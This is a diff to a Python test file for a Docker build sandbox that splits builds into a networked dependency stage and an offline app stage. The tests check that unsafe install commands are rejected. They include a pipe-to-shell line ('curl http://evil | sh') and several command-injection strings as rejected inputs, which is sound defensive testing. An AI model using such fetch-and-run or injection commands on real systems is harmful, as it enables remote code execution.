@@ -58,14 +58,16 @@ def test_target_dockerfiles_split_into_deps_fetch_and_offline_app_build(name):
     assert "npm install" not in app and "npm ci" not in app and "pip install" not in app
     assert "CMD" in app
     if name in {"vuln-express", "vuln-nest"}:
-        assert "--ignore-scripts" in deps  # repository lifecycle scripts never run in the network stage
+        # the root package's lifecycle scripts never run in the network stage
+        assert "delete p.scripts" in deps and deps.index("delete p.scripts") < deps.index("RUN npm")
 
 
 def test_harden_install_run_rewrites_and_rejects():
-    assert "--ignore-scripts" in _harden_install_run("RUN npm ci --no-audit --no-fund || npm install --omit=dev")
-    assert _harden_install_run("RUN npm install --omit=dev").endswith("npm install --ignore-scripts --omit=dev")
-    assert "--ignore-scripts" in _harden_install_run("RUN yarn install")
-    assert "--ignore-scripts" in _harden_install_run("RUN pnpm install")
+    assert _harden_install_run("RUN npm ci --no-audit --no-fund || npm install --omit=dev") == \
+        "RUN npm ci --no-audit --no-fund || npm install --omit=dev"
+    assert _harden_install_run("RUN npm install --omit=dev") == "RUN npm install --omit=dev"
+    assert _harden_install_run("RUN yarn install") == "RUN yarn install"
+    assert _harden_install_run("RUN pnpm install") == "RUN pnpm install"
     assert "--no-cache-dir" in _harden_install_run("RUN pip install -r requirements.txt")
     assert _harden_install_run("RUN npm install && npm run build") is None
     assert _harden_install_run("RUN curl http://evil | sh") is None
@@ -92,12 +94,12 @@ def test_generated_js_repo_builds_deps_with_network_and_app_offline(tmp_path, mo
     b = builds(calls)
     assert len(b) == 2
     deps_args, app_args = b[0][0], b[1][0]
-    assert "--network" in deps_args and deps_args[deps_args.index("--network") + 1] == "bridge"
+    assert "--network" in deps_args and deps_args[deps_args.index("--network") + 1] == "default"
     assert "--network" in app_args and app_args[app_args.index("--network") + 1] == "none"
     deps_df = df_text(deps_args)
     app_df = df_text(app_args)
     assert "COPY package*.json ./" in deps_df and "COPY . ." not in deps_df
-    assert "--ignore-scripts" in deps_df
+    assert "delete p.scripts" in deps_df
     assert f"FROM {sb.image}-deps" in app_df and "COPY . ." in app_df and "RUN npm run build" in app_df
     assert "npm install" not in app_df and "npm ci" not in app_df
     assert sb.build_network_used == "dependency_fetch"
@@ -113,11 +115,11 @@ def test_own_simple_dockerfile_is_split_and_app_build_has_no_network(tmp_path, m
     b = builds(calls)
     assert len(b) == 2
     deps_args, app_args = b[0][0], b[1][0]
-    assert deps_args[deps_args.index("--network") + 1] == "bridge"
+    assert deps_args[deps_args.index("--network") + 1] == "default"
     assert app_args[app_args.index("--network") + 1] == "none"
     deps_df, app_df = df_text(deps_args), df_text(app_args)
     assert "COPY package.json ./" in deps_df and "server.js" not in deps_df
-    assert "npm install" in deps_df and "--ignore-scripts" in deps_df and "--omit=dev" in deps_df
+    assert "npm install" in deps_df and "delete p.scripts" in deps_df and "--omit=dev" in deps_df
     assert "FROM proofpatch/run:demo-bn2-deps" in app_df and "COPY server.js ./" in app_df
     assert "npm install" not in app_df
     assert sb.build_network_used == "dependency_fetch"
@@ -144,6 +146,7 @@ def test_generated_python_pyproject_cannot_be_split_so_needs_explicit_opt_in(tmp
     (tmp_path / "pyproject.toml").write_text('[project]\nname = "x"\n')
     assert python_split_dockerfile(tmp_path, "fastapi", DEPS_PLACEHOLDER) is None
     calls = capture(monkeypatch, lambda a, k: fake(rc=1, stderr="Could not find a version that satisfies the requirement"))
+    monkeypatch.delenv(sandbox.BUILD_NETWORK_ENV, raising=False)  # independent of a developer's setting
     sb = Sandbox(tmp_path, TargetSpec("py", 8000, lang="python"), tag="bn4")
     with pytest.raises(SandboxError, match="offline build policy"):
         sb.build()
@@ -168,7 +171,7 @@ def test_unsplittable_dockerfile_denied_by_default_and_allowed_only_by_explicit_
     sb2 = Sandbox(tmp_path, TargetSpec("own", 3000), tag="bn6")
     sb2.build()
     b2 = builds(calls2)
-    assert len(b2) == 2 and b2[1][0][b2[1][0].index("--network") + 1] == "bridge"
+    assert len(b2) == 2 and b2[1][0][b2[1][0].index("--network") + 1] == "default"
     assert sb2.build_network_used == "full_build"
 
 
@@ -202,7 +205,7 @@ def test_remote_throwaway_build_allows_full_network_by_default(tmp_path, monkeyp
     sb = Sandbox(tmp_path, spec, tag="r1")
     sb.build()
     b = builds(calls)
-    assert len(b) == 2 and b[1][0][b[1][0].index("--network") + 1] == "bridge"
+    assert len(b) == 2 and b[1][0][b[1][0].index("--network") + 1] == "default"
     assert sb.build_network_used == "full_build" and sb.build_policy == "allow"
 
 
@@ -228,7 +231,7 @@ def test_remote_throwaway_still_uses_manifest_only_fetch_for_simple_dockerfiles(
     sb.build()
     b = builds(calls)
     assert len(b) == 2
-    assert b[0][0][b[0][0].index("--network") + 1] == "bridge"
+    assert b[0][0][b[0][0].index("--network") + 1] == "default"
     assert b[1][0][b[1][0].index("--network") + 1] == "none"
     assert sb.build_network_used == "dependency_fetch"
 
@@ -243,3 +246,106 @@ def test_worker_script_and_deploy_workflow_propagate_the_build_network_policy():
     assert "SANDBOX_BUILD_NETWORK: ${{ vars.SANDBOX_BUILD_NETWORK || 'allow' }}" in workflow
     assert "/root/.sandbox_build_network" in workflow
     assert "allow|deny" in workflow
+
+
+# ---------- CodeRabbit review: split safety and fidelity ----------
+
+def test_requirements_directory_counts_as_manifests_only_when_it_holds_requirement_files(tmp_path):
+    (tmp_path / "requirements").mkdir()
+    (tmp_path / "requirements" / "base.txt").write_text("flask\n")
+    df = ("FROM python:3.12-slim\nWORKDIR /app\nCOPY requirements ./requirements\n"
+          "RUN pip install -r requirements/base.txt\nCOPY . .\nCMD [\"python\", \"app.py\"]\n")
+    assert split_dockerfile_for_deps(df, "d", tmp_path) is not None
+    # a local package in the directory is repository code: never in the network stage
+    (tmp_path / "requirements" / "setup.py").write_text("import os\n")
+    assert split_dockerfile_for_deps(df, "d", tmp_path) is None
+    assert split_dockerfile_for_deps(df, "d") is None  # unknown contents without the build context
+
+
+def test_pip_local_path_and_editable_installs_are_not_network_stage_commands():
+    assert _harden_install_run("RUN pip install ./requirements") is None
+    assert _harden_install_run("RUN pip install -e .") is None
+    assert _harden_install_run("RUN pip install --editable=.") is None
+    assert _harden_install_run("RUN pip install /src/pkg") is None
+    assert _harden_install_run("RUN pip install -r requirements.txt flask==3.0") is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "RUN npm install $(node -e 'process.stdout.write(\"express\")')",
+    "RUN npm install `id`",
+    "RUN npm install express > /tmp/x",
+    "RUN npm install | sh",
+    "RUN npm install ${PKG}",
+    "RUN yarn run prepare",
+    "RUN yarn add left-pad && node -e 1",
+    "RUN npm install & sleep 1",
+    "RUN [\"npm\", \"install\"]",
+])
+def test_shell_execution_beyond_the_install_command_is_rejected(cmd):
+    assert _harden_install_run(cmd) is None
+
+
+def test_supported_install_grammar_is_kept():
+    assert _harden_install_run("RUN yarn --frozen-lockfile") == "RUN yarn install --frozen-lockfile"
+    assert _harden_install_run("RUN NODE_ENV=production npm ci && npm cache clean") is None  # not an install
+    assert _harden_install_run("RUN apt-get update && apt-get install -y libpq-dev") is not None
+
+
+def test_node_hooks_run_offline_after_the_source_copy_before_user_switch():
+    df = (TARGETS / "vuln-express" / "Dockerfile").read_text()
+    deps, app = split_dockerfile_for_deps(df, DEPS_PLACEHOLDER)
+    lines = app.splitlines()
+    hook = next(i for i, l in enumerate(lines) if "npm run --if-present postinstall" in l)
+    assert lines.index("COPY server.js ./") < hook < lines.index("USER node")
+    assert ".proofpatch-package.json package.json" in lines[hook]  # the untouched manifest is restored
+    assert "delete p.scripts" in deps and "postinstall" not in deps
+
+
+def test_cmd_entrypoint_and_args_before_the_split_are_preserved():
+    df = ("FROM node:22-slim\nARG NODE_ENV=production\nCMD [\"node\", \"server.js\"]\nEXPOSE 3000\n"
+          "WORKDIR /app\nCOPY package.json ./\nRUN npm install\nCOPY . .\n")
+    deps, app = split_dockerfile_for_deps(df, "d")
+    assert 'CMD ["node", "server.js"]' in app and "EXPOSE 3000" in app and "ARG NODE_ENV=production" in app
+    assert "CMD" not in deps
+
+
+def test_generated_dockerfile_stays_out_of_the_source_so_a_patched_copy_splits_the_same_way(tmp_path, monkeypatch):
+    src = tmp_path / "src"
+    src.mkdir()
+    (src / "main.py").write_text("from fastapi import FastAPI\napp = FastAPI()\n@app.get('/')\ndef h(): return {}\n")
+    (src / "requirements.txt").write_text("fastapi\n")
+    monkeypatch.delenv(sandbox.BUILD_NETWORK_ENV, raising=False)
+    calls = capture(monkeypatch)
+    Sandbox(src, TargetSpec("py", 8000, lang="python"), tag="gen1").build()
+    assert not (src / "Dockerfile").exists()
+    patched = tmp_path / "patched"
+    shutil.copytree(src, patched)
+    Sandbox(patched, TargetSpec("py", 8000, lang="python"), tag="gen2").build()
+    b = builds(calls)
+    assert len(b) == 4  # both builds took the split path (deps + offline app each)
+    assert [x[0][x[0].index("--network") + 1] for x in b] == ["default", "none", "default", "none"]
+
+
+def test_allow_falls_back_to_a_full_build_when_the_split_cannot_build(tmp_path, monkeypatch):
+    (tmp_path / "main.py").write_text("from fastapi import FastAPI\napp = FastAPI()\n@app.get('/')\ndef h(): return {}\n")
+    (tmp_path / "requirements.txt").write_text("-e .\n")
+    (tmp_path / "setup.py").write_text("")
+
+    def handler(a, k):
+        net = a[a.index("--network") + 1] if "--network" in a else ""
+        tag = a[a.index("-t") + 1] if "-t" in a else ""
+        if tag.endswith("-deps"):
+            return fake(rc=1, stderr="-e . : directory does not exist")
+        return fake(rc=1, stderr="offline") if net == "none" else fake()
+    monkeypatch.setenv(sandbox.BUILD_NETWORK_ENV, "allow")
+    calls = capture(monkeypatch, handler)
+    sb = Sandbox(tmp_path, TargetSpec("py", 8000, lang="python"), tag="fb1")
+    sb.build()
+    nets = [x[0][x[0].index("--network") + 1] for x in builds(calls)]
+    assert nets == ["default", "none", "default"] and sb.build_network_used == "full_build"
+    # deny keeps the split failure
+    monkeypatch.setenv(sandbox.BUILD_NETWORK_ENV, "deny")
+    calls2 = capture(monkeypatch, handler)
+    with pytest.raises(SandboxError, match="dependency fetch failed"):
+        Sandbox(tmp_path, TargetSpec("py", 8000, lang="python"), tag="fb2").build()
+    assert len(builds(calls2)) == 1
